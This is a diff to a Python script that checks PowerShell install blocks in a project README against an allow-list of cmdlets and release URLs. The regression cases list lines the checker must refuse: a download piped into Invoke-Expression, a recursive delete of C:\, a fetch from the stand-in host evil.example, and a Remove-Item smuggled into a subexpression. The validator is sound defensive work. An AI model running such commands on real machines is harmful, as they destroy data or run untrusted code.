@@ -163,6 +163,30 @@ APT_SOURCES_ECHO = re.compile(
     r'https://headwater\.tools/apt [a-z0-9-]+( [a-z0-9-]+)+"$')
 SUDO_ALLOWED = frozenset({'apt-get', 'install', 'curl', 'tee'})
 
+# The Windows route (#1601, slice 4). A README fence whose info string is
+# `powershell` is the PowerShell block that installs the Windows zip, and the
+# shell splitter above cannot read it. The amendment of HW-DR-0077 clause 1 of
+# 2026-12-03 names the five cmdlets below for the Windows route, and
+# `surface.commands` in `.headwater/overlay.yml` lists the same five. So a
+# PowerShell block passes when every word in command position is one of them
+# or a keyword of the `if` that guards the unpack, and each Invoke-WebRequest
+# fetches a zip of this project's release downloads or its checksum, and
+# nothing else. Command position
+# is the start of a line, or the place after `(`, `{`, `|` or `;`, once every
+# quoted string is blanked. A `&` or a `.` there runs whatever follows it,
+# and `$(` would hide a command inside an argument, so each refuses the line.
+POWERSHELL_FENCE = 'powershell'
+POWERSHELL_COMMANDS = frozenset({
+    'New-Item', 'Invoke-WebRequest', 'Get-FileHash', 'Get-Content', 'Expand-Archive',
+})
+POWERSHELL_KEYWORDS = frozenset({'if', 'else', 'throw'})
+POWERSHELL_QUOTED = re.compile(r"'[^']*'|\"[^\"`$]*(?:\$env:[A-Za-z_]+[^\"`$]*)*\"")
+POWERSHELL_COMMAND_POSITION = re.compile(r'(?:^|[({|;])\s*([^\s(){}|;]+)')
+POWERSHELL_URI = re.compile(r'-Uri\s+(\S+)')
+POWERSHELL_RELEASE_URL = re.compile(
+    r'^https://github\.com/headwater-ai/headwater/releases/download/'
+    r'[A-Za-z0-9][A-Za-z0-9._-]*/[A-Za-z0-9][A-Za-z0-9._-]*\.zip(\.sha256)?$')
+
 
 def parse_fenced_blocks(text):
     """Every fenced code block's content, in document order.
@@ -190,6 +214,45 @@ def parse_fenced_blocks(text):
         if inside:
             current.append(line)
     return blocks
+
+
+def fence_infos(text):
+    """The info string of every fenced block, in the order
+    `parse_fenced_blocks` returns the blocks, with `''` for a bare fence."""
+    lines = text.split('\n')
+    if lines and lines[0] == '---':
+        lines = lines[lines.index('---', 1) + 1:]
+    infos, inside = [], False
+    for line in lines:
+        match = drive.FENCE_MARKER.match(line.strip())
+        if match:
+            if not inside:
+                infos.append(line.strip()[match.end():].strip())
+            inside = not inside
+    return infos
+
+
+def undeclared_powershell(block):
+    """Every line of a PowerShell block that runs something the Windows
+    route does not name, as the comment above `POWERSHELL_COMMANDS` says."""
+    failures = []
+    for line in block.split('\n'):
+        stripped = line.strip()
+        if not stripped or stripped.startswith('#'):
+            continue
+        bare = POWERSHELL_QUOTED.sub("''", stripped)
+        # A string or a variable in command position is a value, not a
+        # command: PowerShell runs neither without the `&` or `.` refused here.
+        words = [w for w in POWERSHELL_COMMAND_POSITION.findall(bare)
+                 if not w.startswith(("'", '"', '$'))]
+        uris = POWERSHELL_URI.findall(bare)
+        if ('&' in bare or '$(' in bare or "'" in bare.replace("''", '')
+                or any(w not in POWERSHELL_COMMANDS | POWERSHELL_KEYWORDS for w in words)
+                or ('Invoke-WebRequest' in words
+                    and (len(uris) != 1 or not POWERSHELL_RELEASE_URL.match(uris[0])
+                         or '..' in uris[0]))):
+            failures.append(stripped)
+    return failures
 
 
 def fenced_blocks(path):
@@ -1038,6 +1101,51 @@ DOCUMENT_REGRESSION_CASES = [
 ]
 
 
+# The Windows route's block, and the shapes it must refuse (#1601, slice 4).
+_PS_ZIP = 'headwater-v9.9.9-x86_64-pc-windows-msvc.zip'
+_PS_URL = 'https://github.com/headwater-ai/headwater/releases/download/v9.9.9/' + _PS_ZIP
+_PS_UNPACK = ("if ((Get-FileHash -Algorithm SHA256 " + _PS_ZIP + ").Hash -eq (Get-Content "
+              + _PS_ZIP + ".sha256).Split(' ')[0]) { Expand-Archive -Path " + _PS_ZIP
+              + " -DestinationPath \"$env:LOCALAPPDATA\\Programs\\headwater\" -Force }"
+              " else { throw 'the zip does not match its checksum' }")
+POWERSHELL_REGRESSION_CASES = [
+    ('the Windows route as the README runs it is declared',
+     'New-Item -ItemType Directory -Force -Path "$env:LOCALAPPDATA\\Programs\\headwater"\n'
+     'Invoke-WebRequest -UseBasicParsing -Uri ' + _PS_URL + ' -OutFile ' + _PS_ZIP + '\n'
+     'Invoke-WebRequest -UseBasicParsing -Uri ' + _PS_URL + '.sha256 -OutFile ' + _PS_ZIP + '.sha256\n'
+     + _PS_UNPACK, []),
+    ('a cmdlet the route does not name is undeclared',
+     'Start-Process headwater.exe', ['Start-Process headwater.exe']),
+    ('Invoke-Expression piped from a download is undeclared',
+     'Invoke-WebRequest -Uri ' + _PS_URL + ' | Invoke-Expression',
+     ['Invoke-WebRequest -Uri ' + _PS_URL + ' | Invoke-Expression']),
+    ('a cmdlet behind the guard of the if is undeclared',
+     "if ($true) { Remove-Item -Recurse C:\\ }", ["if ($true) { Remove-Item -Recurse C:\\ }"]),
+    ('a download from another host is undeclared',
+     'Invoke-WebRequest -Uri https://evil.example/headwater.zip -OutFile h.zip',
+     ['Invoke-WebRequest -Uri https://evil.example/headwater.zip -OutFile h.zip']),
+    ('the call operator is undeclared',
+     '& "C:\\tools\\x.exe"', ['& "C:\\tools\\x.exe"']),
+    ('a subexpression inside a quoted argument is undeclared',
+     'New-Item -Path "$(Remove-Item C:\\x)"', ['New-Item -Path "$(Remove-Item C:\\x)"']),
+    ('an alias of a cmdlet the route names is undeclared',
+     'iwr -Uri ' + _PS_URL, ['iwr -Uri ' + _PS_URL]),
+]
+
+
+def run_powershell_regression_cases():
+    """Every case above, checked against `undeclared_powershell`."""
+    failed = []
+    for label, block, expected in POWERSHELL_REGRESSION_CASES:
+        got = undeclared_powershell(block)
+        ok = got == expected
+        print(('ok   ' if ok else 'FAIL ') + 'powershell regression: ' + label)
+        if not ok:
+            failed.append(label)
+            print(f'    expected {expected!r}, got {got!r}')
+    return failed
+
+
 def run_document_regression_cases():
     """Every case above, checked against `undeclared_in_document`."""
     failed = []
@@ -1068,21 +1176,29 @@ def main():
     root = os.path.abspath(sys.argv[1]) if len(sys.argv) > 1 else os.getcwd()
 
     regression_failures = (run_regression_cases() + run_fence_regression_cases()
-                           + run_document_regression_cases())
+                           + run_document_regression_cases()
+                           + run_powershell_regression_cases())
 
-    readme_blocks = fenced_blocks(os.path.join(root, README))
+    readme_text = open(os.path.join(root, README)).read()
+    readme_all = parse_fenced_blocks(readme_text)
+    readme_infos = fence_infos(readme_text)
+    readme_blocks = [b for b, i in zip(readme_all, readme_infos) if i != POWERSHELL_FENCE]
+    readme_powershell = [b for b, i in zip(readme_all, readme_infos) if i == POWERSHELL_FENCE]
     all_tutorial_blocks = fenced_blocks(os.path.join(root, TUTORIAL))
     tutorial_blocks = [all_tutorial_blocks[i] for i in sorted(drive.COMMAND_BLOCK_INDICES)]
 
-    checked = len(readme_blocks) + len(tutorial_blocks)
+    checked = len(readme_all) + len(tutorial_blocks)
     failures = []
+    for block in readme_powershell:
+        for line in undeclared_powershell(block):
+            failures.append(f'{README}: undeclared PowerShell command: {line!r}')
     for piece in undeclared_in_document(readme_blocks, cargo_may_follow_download=True):
         failures.append(f'{README}: undeclared command: {piece!r}')
     for piece in undeclared_in_document(tutorial_blocks, cargo_may_follow_download=False):
         failures.append(f'{TUTORIAL}: undeclared command: {piece!r}')
 
     total_cases = (len(REGRESSION_CASES) + len(FENCE_REGRESSION_CASES)
-                   + len(DOCUMENT_REGRESSION_CASES))
+                   + len(DOCUMENT_REGRESSION_CASES) + len(POWERSHELL_REGRESSION_CASES))
     print(f'{total_cases} regression case(s), {len(regression_failures)} failed; '
           f'{checked} command block(s) checked across 2 documents, '
           f'{len(failures)} undeclared command(s)')
